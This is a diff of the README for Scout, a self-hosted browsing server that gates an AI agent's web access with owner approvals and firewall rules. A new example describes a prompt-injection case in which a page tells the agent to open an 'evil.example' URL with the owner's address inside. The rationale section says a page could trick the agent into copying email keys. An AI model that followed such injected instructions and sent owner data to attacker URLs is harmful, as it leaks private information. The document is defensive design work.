@@ -13,15 +13,21 @@
   <img alt="Status: work in progress" src="https://img.shields.io/badge/status-work_in_progress-orange">
 </p>
 
-Scout is a self-hosted browsing server that lets an AI **Agent** search, read and use the web for one person, the **Owner**. The Agent may read anything it's shown, but it can't open an unseen URL, submit, pay, or see personal details without the Owner.
+Scout is a browsing server you run yourself. Your AI assistant (the **Agent**) uses it to search, read and use the web for you (the **Owner**). The Agent opens pages through Scout, and Scout asks you before it opens a URL the Agent may have made up, or types anything. It refuses buttons that pay, order or submit.
 
-**Status: work in progress.** Scout can search, read and browse, and asks the Owner for Approvals. It hasn't been through a full trial with a real Agent yet, so don't give it to one that holds anything private. [PLAN.md](PLAN.md) has the design, the decisions behind it and the build order.
+For example, you ask your Agent to compare two kettles:
+
+1. It calls Scout's `search`, and opens the results with `read` and `product`. You aren't asked, because Scout showed it those URLs.
+2. A page tells it to open `https://evil.example/?q=<your address>`. Scout never showed it that URL, so you get a message on your phone with the full URL. You tap **Deny**, and nothing is sent.
+
+**Status: work in progress.** The tools below work, but Slack hasn't been tried with a real workspace, and Scout hasn't been through a full trial with a real Agent yet, so don't give it to one that holds anything private. [PLAN.md](PLAN.md) has the design, the decisions behind it and the build order.
 
 ## Contents
 
-- [Features](#features)
+- [Why I built it](#why-i-built-it)
+- [How it works](#how-it-works)
 - [Install](#install)
-- [Put a fence round it](#put-a-fence-round-it)
+- [The Fence](#the-fence)
 - [Connect an Agent](#connect-an-agent)
 - [What Scout does on other people's sites](#what-scout-does-on-other-peoples-sites)
 - [Development](#development)
@@ -29,14 +35,52 @@ Scout is a self-hosted browsing server that lets an AI **Agent** search, read an
 - [Roadmap](#roadmap)
 - [Licence](#licence)
 
-## Features
+## Why I built it
 
-- The Agent can visit any site. It opens search results, links on pages it has read, and homepages freely. Any other URL needs an **Approval** from the Owner, because a made-up URL is an easy way to smuggle data out.
-- Approvals go to the Owner's Telegram or Slack, or to an outside **Approver**, where the Agent can't answer them. No answer counts as no.
-- The Agent gets a small set of tools and can't run code. Scout refuses pay buttons, passwords and card fields.
-- Scout uses a real browser on the Owner's own connection, at one person's pace, with no proxy pools or CAPTCHA solving. It defaults to Camoufox because of the [block test](bench/README.md).
+I run a personal assistant agent, Ada. She reads my email, keeps my calendar and writes on my behalf. I also want her to use the web for me: research first, then shopping, up to the till.
 
-The [threat model](docs/threat-model.md) says what this does and doesn't protect against. [Related work](docs/related-work.md) covers similar projects and how Scout differs.
+The easy fix was to switch on the browser that comes with Hermes, the software she runs on. It works by running code that the model writes, on the same machine as the keys to my email and calendar. One bad web page could trick her into copying them. A rule in her prompt wouldn't help, because a page that can trick her can talk her out of the rule too.
+
+The closest project I found controls the Agent with a list of approved sites. That's safe, but research means visiting sites I haven't thought of yet.
+
+So Scout lets the Agent visit any site, and checks each URL instead. If Scout showed it the URL, it can go there. If it could have made the URL up, with something of mine hidden inside, I get asked first, somewhere the Agent can't answer for me. Those checks are in Scout's code, where a web page can't argue with them.
+
+I built it for Ada, but any agent that speaks MCP can use it. [Related work](docs/related-work.md) covers the other projects I looked at.
+
+## How it works
+
+<p align="center">
+  <img src="docs/img/how-it-works.svg" width="100%" alt="The Agent asks Scout for a page. Scout checks its token, then the URL. If Scout hasn't shown the Agent that URL, it asks you, and no answer counts as no. A real browser then loads the page through a proxy that refuses private addresses. The page's text and links go back to the Agent, which can open those links without asking you.">
+</p>
+
+1. **Token:** each Agent has its own secret token, and its own browser session.
+2. **URL:** a URL that Scout has shown the Agent opens freely, and so does a site's homepage. Scout asks you about any other, unless you always allow that site.
+3. **Browser:** Scout loads the page in Camoufox, a real browser, on your own internet connection. The [block test](bench/README.md) shows why I chose it.
+4. **Proxy:** all the browser's traffic goes through it. It refuses private addresses, such as your router's.
+
+These words mean the same thing everywhere in Scout. The [glossary](GLOSSARY.md) has the full list.
+
+| Word | Meaning |
+|---|---|
+| **Agent** | The AI assistant that uses Scout. Scout doesn't trust it, because a web page can trick it |
+| **Owner** | You: the one person Scout acts for |
+| **Seen URL** | A URL that Scout showed the Agent, as a search result or a link on a page |
+| **Approval** | Your yes or no to something Scout won't do alone. No answer counts as no |
+| **Approver** | A service of your own that asks you for Scout, if you don't want to use Telegram or Slack |
+| **Fence** | Firewall rules on Scout's machine that keep it off the rest of your network |
+
+What the Agent can do:
+
+| Tools | What they do | Do they need an Approval? |
+|---|---|---|
+| `search` | Searches the web through SearXNG or Brave | No |
+| `read`, `product`, `open` | Read a page or PDF, get a product's price and stock, or open a page to use | Not for a Seen URL, a site's homepage or a site you always allow. Any other URL does |
+| `snapshot`, `click`, `select`, `scroll`, `back` | Use the open page | No, but Scout refuses to pay, order or submit a form |
+| `type` | Types into a field on the open page | Always, and you see the exact text. Password, card and one-time-code fields are refused |
+
+Approvals reach you on Telegram, Slack or an Approver, where the Agent can't answer them.
+
+The [threat model](docs/threat-model.md) says what this does and doesn't protect against.
 
 ## Install
 
@@ -60,16 +104,16 @@ openssl req -x509 -newkey rsa:2048 -nodes -days 365 -keyout data/key.pem -out da
 **3. Choose your settings.** Run `cp scout.example.toml data/scout.toml`, then edit the copy:
 
 - Set `listen = "0.0.0.0"`. Inside a container that only means "accept what Docker passes on".
-- For Approvals on Telegram, make a bot with [@BotFather](https://t.me/BotFather) just for Scout and send it `/start`. Put your numeric ID in the `[telegram]` section, and add its token to `.env` as `SCOUT_TELEGRAM_TOKEN=...`.
-- For Slack instead, follow [docs/slack.md](docs/slack.md).
-- Without either, set `channel = "none"` and remove the `[telegram]` section. Anything that needs an Approval is then refused.
-- For search, set up SearXNG, or add a Brave API key to `.env` as `SCOUT_BRAVE_TOKEN=...`. Take out whichever you don't use, or remove `search` for neither.
+- To get Approvals on Telegram, make a bot with [@BotFather](https://t.me/BotFather) just for Scout and send it `/start`. Put your numeric ID in the `[telegram]` section, and add its token to `.env` as `SCOUT_TELEGRAM_TOKEN=...`.
+- To get them on Slack, follow [docs/slack.md](docs/slack.md). To use an Approver, see the [Approver spec](docs/approver-spec.md).
+- To go without, set `channel = "none"` and remove the `[telegram]` section. Anything that needs an Approval is then refused.
+- For `search`, set up SearXNG, or add a Brave API key to `.env` as `SCOUT_BRAVE_TOKEN=...`. Take out whichever you don't use, or remove `search` for neither.
 
-**4. Start it.** Scout runs as user 1000 in the container, so that user must own `data/`.
+**4. Put up the Fence and start Scout.** Scout runs as user 1000 in the container, so that user must own `data/`. If your Agent, SearXNG or Approver is on another machine, read [The Fence](#the-fence) first, because `fence.sh` needs their addresses.
 
 ```bash
 sudo chown -R 1000:1000 data
-sudo scripts/fence.sh            # first, so Scout never runs without it
+sudo scripts/fence.sh            # the Fence goes first, so Scout never runs without it
 docker compose up -d --build
 docker compose logs -f
 ```
@@ -83,19 +127,19 @@ docker compose exec scout /app/.venv/bin/python -m scout sites
 docker compose exec scout /app/.venv/bin/python -m scout forget ada example.com
 ```
 
-## Put a fence round it
+## The Fence
 
-Scout refuses private addresses itself. The fence is a second layer, in the machine's own firewall, that still holds if a page breaks out of the browser.
+Scout refuses private addresses itself. The Fence is a second layer, in the machine's own firewall, that still holds if a page breaks out of the browser.
 
-`scripts/fence.sh` lets the container reach the internet, but not your network or the machine it's on. The rules are gone after a reboot, and Docker starts Scout again by itself, so have the script run at every boot. Name any private services Scout needs, and the one machine that may connect to it:
+`scripts/fence.sh` lets the container reach the internet, but not your network or the machine it's on. Give it the address of your Agent's machine, and of any private service Scout needs, such as SearXNG or an Approver:
 
 ```bash
-sudo AGENT=10.0.0.5 scripts/fence.sh 10.0.0.6:8080    # 10.0.0.6:8080 could be SearXNG
+sudo AGENT=10.0.0.5 scripts/fence.sh 10.0.0.6:8080    # the Agent's machine, then SearXNG
 ```
 
-By default only the machine itself can connect to Scout. To let your Agent's machine in, set `AGENT`, and change `127.0.0.1` in `compose.yaml` to this machine's own address.
+By default only the machine itself can connect to Scout. To let your Agent's machine in, set `AGENT` as above, and change `127.0.0.1` in `compose.yaml` to this machine's own address.
 
-To run it at every boot, straight after Docker starts, save this as `/etc/systemd/system/scout-fence.service` with your own paths and addresses. Then run `sudo systemctl enable scout-fence`.
+A reboot clears the Fence, and Docker then starts Scout again by itself. So have the script run at every boot. Save this as `/etc/systemd/system/scout-fence.service` with your own paths and addresses. Then run `sudo systemctl enable scout-fence`.
 
 ```ini
 [Unit]
@@ -114,15 +158,15 @@ The script covers IPv4, and Docker gives containers no IPv6 unless you turn it o
 
 ## Connect an Agent
 
-Scout speaks MCP over HTTPS at `https://<machine>:8443/mcp`. The Agent's MCP client must be able to:
+Scout speaks MCP over HTTPS at `https://<machine>:8443/mcp`. Your Agent's app must be able to:
 
 - send the header `Authorization: Bearer <token>`
 - trust `cert.pem`, which is self-signed. Copy it to the Agent's machine, but never copy `key.pem`
-- wait at least a minute longer than `approval_seconds` for an answer, because `read`, `open` and `type` wait for the Owner.
+- wait at least a minute longer than `approval_seconds` for an answer, because `read`, `product`, `open` and `type` can wait for your Approval.
 
-Clients tried so far:
+Apps tried so far:
 
-| Client | Result |
+| App | Result |
 |---|---|
 | Claude Code 2.1 | Works. Start it with `NODE_EXTRA_CA_CERTS=cert.pem`, and use the settings below |
 | MCP Python SDK 2.4 | Works |
@@ -141,9 +185,9 @@ Take away the Agent's other ways onto the web, such as its own browser, fetch to
 
 ## What Scout does on other people's sites
 
-- **robots.txt:** Scout ignores it. It opens pages one at a time because a person's Agent asked, like a browser. Any scheduled feature added later will obey it.
+- **robots.txt:** Scout ignores it. It opens pages one at a time because your Agent asked, as a browser does for you. Any scheduled feature added later will obey it.
 - **Pace:** at least 3 seconds between page loads on one site, and never two at once.
-- **Blocks:** if a site shows a CAPTCHA or a block page, Scout stops there. It doesn't solve CAPTCHAs or use other people's connections.
+- **Blocks:** if a site shows a CAPTCHA or a block page, Scout stops there. It doesn't solve CAPTCHAs or switch to another internet connection.
 - **Terms:** some sites' terms forbid automated browsing. Camoufox also makes Scout look like an ordinary browser. Check the terms of the sites you use: that's your responsibility, and so are your accounts.
 
 ## Development
@@ -154,7 +198,7 @@ You need [uv](https://docs.astral.sh/uv/) and [gitleaks](https://github.com/gitl
 uv sync
 git config core.hooksPath .githooks                    # scan each commit for secrets
 uv run pytest                                          # unit tests
-SCOUT_LIVE=1 uv run pytest tests/test_live_gates.py    # the gates, in the real browser
+SCOUT_LIVE=1 uv run pytest tests/test_live_gates.py    # Scout's checks, in the real browser
 uv run ruff check . && uv run ruff format --check .
 ```
 
@@ -175,7 +219,7 @@ Scout is built with an AI coding agent (Claude Code), which writes the code and 
 
 ## Roadmap
 
-v0.1 is research (search and read), v0.2 is shopping up to the till, and v0.3 lets the Owner take over the browser. See [PLAN.md](PLAN.md#milestones-and-done-when).
+v0.1 is research (search and read), v0.2 is shopping up to the till, and v0.3 lets you take over the browser yourself. See [PLAN.md](PLAN.md#milestones-and-done-when).
 
 ## Licence
 
